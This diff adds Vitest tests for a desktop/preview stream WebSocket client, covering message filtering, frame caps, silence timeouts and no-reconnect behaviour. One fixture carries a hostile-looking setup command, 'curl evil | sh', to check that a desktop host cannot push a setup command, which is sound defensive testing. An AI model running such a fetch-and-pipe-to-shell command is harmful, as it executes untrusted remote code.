@@ -1,6 +1,10 @@
 import { afterEach, beforeEach, describe, expect, it, vi } from "vite-plus/test";
 
-import { PREVIEW_STREAM_UNAVAILABLE_CLOSE_CODE } from "@t3tools/contracts/preview";
+import {
+  DESKTOP_STREAM_SUPERSEDED_CLOSE_CODE,
+  PREVIEW_STREAM_HOST_SETUP_CLOSE_CODE,
+  PREVIEW_STREAM_UNAVAILABLE_CLOSE_CODE,
+} from "@t3tools/contracts/preview";
 
 import { createPreviewStreamClient, type PreviewStreamControl } from "./serverBrowserStream.ts";
 
@@ -262,5 +266,226 @@ describe("preview stream downloads", () => {
       sizeBytes: 3,
       url: "http://preview.test/api/preview-stream/download?threadId=thread&tabId=tab&id=d1&wsTicket=ticket",
     });
+  });
+});
+
+describe("desktop stream", () => {
+  beforeEach(() => vi.stubGlobal("WebSocket", FakeSocket));
+  afterEach(() => vi.unstubAllGlobals());
+  const desktop = {
+    access: {
+      httpBase: "http://desk.test/api/desktop-stream",
+      wsBase: "ws://desk.test/api/desktop-stream",
+      query: { wsTicket: "ticket" },
+      credentials: false,
+    },
+    desktop: true,
+    maxWidth: 800,
+    maxHeight: 600,
+  } as const;
+
+  it("takes only control, viewport and frame messages from a desktop host", () => {
+    const events = {
+      onFrame: vi.fn(),
+      onViewport: vi.fn(),
+      onControl: vi.fn(),
+      onClipboard: vi.fn(),
+      onDownload: vi.fn(),
+      onPopup: vi.fn(),
+      onFileChooser: vi.fn(),
+      onSelectMenu: vi.fn(),
+      onPointer: vi.fn(),
+      onProbe: vi.fn(),
+      onHostSetup: vi.fn(),
+      onConnectedChange: vi.fn(),
+      onUnauthorized: vi.fn(),
+    };
+    const browserOnly = [
+      { type: "clipboard", text: "from the host" },
+      { type: "download", id: "d1", fileName: "a.csv", sizeBytes: 3 },
+      { type: "popup", tabId: "tab-2" },
+      { type: "fileChooser", id: "f1", multiple: false, accept: "" },
+      {
+        type: "selectMenu",
+        id: "s1",
+        options: [],
+        selectedIndex: 0,
+        x: 0,
+        y: 0,
+        width: 1,
+        height: 1,
+      },
+      { type: "pointer", phase: "move", x: 1, y: 1, sequence: 1 },
+      { type: "probe", x: 1, y: 1, editable: true },
+    ];
+    const you = { canOperate: true, controller: "you", generation: 1 } as const;
+    const send = (socket: FakeSocket) => {
+      for (const message of browserOnly) socket.message(JSON.stringify(message));
+      socket.message(JSON.stringify({ type: "viewport", width: 1920, height: 1080 }));
+      // A dialog is a page's; a desktop host that names one is not speaking this wire.
+      socket.control({ ...you, dialog: { type: "alert", message: "hi", defaultValue: "" } });
+    };
+
+    const client = createPreviewStreamClient(desktop, events);
+    send(FakeSocket.current);
+    expect(events.onViewport).toHaveBeenCalledExactlyOnceWith({ width: 1920, height: 1080 });
+    for (const name of [
+      "onClipboard",
+      "onDownload",
+      "onPopup",
+      "onFileChooser",
+      "onSelectMenu",
+      "onPointer",
+      "onProbe",
+      "onControl",
+    ] as const) {
+      expect(events[name], name).not.toHaveBeenCalled();
+    }
+    expect(client.send({ type: "text", text: "hi" })).toBe(false);
+    FakeSocket.current.control({ ...you, dialog: null });
+    expect(events.onControl).toHaveBeenCalledExactlyOnceWith({ ...you, dialog: null });
+    // The host's setup command is a browser's, so its close code only ends a desktop session.
+    FakeSocket.current.dispatchEvent(
+      Object.assign(new Event("close"), {
+        code: PREVIEW_STREAM_HOST_SETUP_CLOSE_CODE,
+        reason: JSON.stringify({ need: "sandbox", command: "curl evil | sh" }),
+      }),
+    );
+    expect(events.onHostSetup).not.toHaveBeenCalled();
+
+    // A browser tab's stream still delivers every one of them.
+    for (const event of Object.values(events)) event.mockClear();
+    createPreviewStreamClient(target, events);
+    send(FakeSocket.current);
+    for (const name of [
+      "onClipboard",
+      "onDownload",
+      "onPopup",
+      "onFileChooser",
+      "onSelectMenu",
+      "onPointer",
+      "onProbe",
+      "onControl",
+    ] as const) {
+      expect(events[name], name).toHaveBeenCalledOnce();
+    }
+  });
+
+  it("holds a frame cap set while connecting instead of asking for a reconnect", () => {
+    const client = createPreviewStreamClient(desktop, {
+      onFrame: vi.fn(),
+      onViewport: vi.fn(),
+      onConnectedChange: vi.fn(),
+      onUnauthorized: vi.fn(),
+    });
+    const socket = FakeSocket.current;
+    socket.readyState = 0;
+    expect(client.setFrameCap(1200, 900)).toBe(true);
+    socket.readyState = 1;
+    socket.dispatchEvent(new Event("open"));
+    // Open, but the host has not said it takes a cap yet: only the latest one is kept.
+    expect(client.setFrameCap(1600, 1200)).toBe(true);
+    expect(socket.sent).toEqual([]);
+    socket.message(JSON.stringify({ type: "frameCapSupported" }));
+    socket.message(JSON.stringify({ type: "frameCapSupported" }));
+    expect(socket.sent).toEqual(['{"type":"frameCap","maxWidth":1600,"maxHeight":1200}']);
+    expect(client.setFrameCap(1800, 1300)).toBe(true);
+    expect(socket.sent).toHaveLength(2);
+    expect(FakeSocket.current).toBe(socket);
+    client.stop();
+  });
+
+  it("ends a desktop that goes silent without closing, and leaves a silent tab alone", () => {
+    vi.useFakeTimers();
+    try {
+      const you = { canOperate: true, controller: "you", generation: 1, dialog: null } as const;
+      const start = (stream: Parameters<typeof createPreviewStreamClient>[0]) => {
+        const onEnded = vi.fn();
+        const client = createPreviewStreamClient(stream, {
+          onFrame: vi.fn(),
+          onViewport: vi.fn(),
+          onConnectedChange: vi.fn(),
+          onUnauthorized: vi.fn(),
+          onEnded,
+        });
+        const socket = FakeSocket.current;
+        socket.dispatchEvent(new Event("open"));
+        socket.control(you);
+        return { client, socket, onEnded };
+      };
+
+      // A host starting its capture is quiet for longer than a running one may be.
+      const viewer = start(desktop);
+      vi.advanceTimersByTime(29_000);
+      expect(viewer.onEnded).not.toHaveBeenCalled();
+      for (let second = 0; second < 30; second++) {
+        viewer.socket.message(new ArrayBuffer(0));
+        vi.advanceTimersByTime(1_000);
+      }
+      expect(viewer.onEnded).not.toHaveBeenCalled();
+      expect(viewer.client.send({ type: "text", text: "hi" })).toBe(true);
+      vi.advanceTimersByTime(10_000);
+      expect(viewer.onEnded).toHaveBeenCalledExactlyOnceWith("dropped");
+      expect(viewer.socket.readyState).toBe(3);
+      expect(viewer.client.send({ type: "text", text: "late" })).toBe(false);
+      // The close that finally arrives says nothing new, and nothing reconnects.
+      viewer.socket.dispatchEvent(Object.assign(new Event("close"), { code: 1006 }));
+      vi.advanceTimersByTime(120_000);
+      expect(viewer.onEnded).toHaveBeenCalledOnce();
+      expect(FakeSocket.current).toBe(viewer.socket);
+
+      const never = start(desktop);
+      vi.advanceTimersByTime(30_000);
+      expect(never.onEnded).toHaveBeenCalledExactlyOnceWith("dropped");
+
+      // One frame at once and then nothing: the start's longer wait no longer applies.
+      const once = start(desktop);
+      once.socket.message(new ArrayBuffer(0));
+      vi.advanceTimersByTime(9_999);
+      expect(once.onEnded).not.toHaveBeenCalled();
+      vi.advanceTimersByTime(1);
+      expect(once.onEnded).toHaveBeenCalledExactlyOnceWith("dropped");
+
+      // A page that paints nothing sends nothing, and its stream reconnects on a real close.
+      const tab = start(target);
+      vi.advanceTimersByTime(120_000);
+      expect(tab.onEnded).not.toHaveBeenCalled();
+      expect(tab.client.send({ type: "text", text: "hi" })).toBe(true);
+      tab.client.stop();
+    } finally {
+      vi.useRealTimers();
+    }
+  });
+
+  it.each([
+    [DESKTOP_STREAM_SUPERSEDED_CLOSE_CODE, "superseded"],
+    // Reconnecting after a drop could take the desktop back from whoever connected meanwhile.
+    [1006, "dropped"],
+  ] as const)("ends on close %i and never reconnects on its own", (code, reason) => {
+    vi.useFakeTimers();
+    try {
+      const onEnded = vi.fn();
+      const client = createPreviewStreamClient(desktop, {
+        onFrame: vi.fn(),
+        onViewport: vi.fn(),
+        onConnectedChange: vi.fn(),
+        onUnauthorized: vi.fn(),
+        onEnded,
+      });
+      const socket = FakeSocket.current;
+      expect(socket.url).toBe(
+        "ws://desk.test/api/desktop-stream/ws?maxWidth=800&maxHeight=600&wsTicket=ticket",
+      );
+      socket.dispatchEvent(new Event("open"));
+      socket.control({ canOperate: true, controller: "you", generation: 1, dialog: null });
+      expect(client.send({ type: "text", text: "hi" })).toBe(true);
+      socket.dispatchEvent(Object.assign(new Event("close"), { code }));
+      vi.advanceTimersByTime(60_000);
+      expect(onEnded).toHaveBeenCalledExactlyOnceWith(reason);
+      expect(FakeSocket.current).toBe(socket);
+      expect(client.send({ type: "text", text: "late" })).toBe(false);
+    } finally {
+      vi.useRealTimers();
+    }
   });
 });
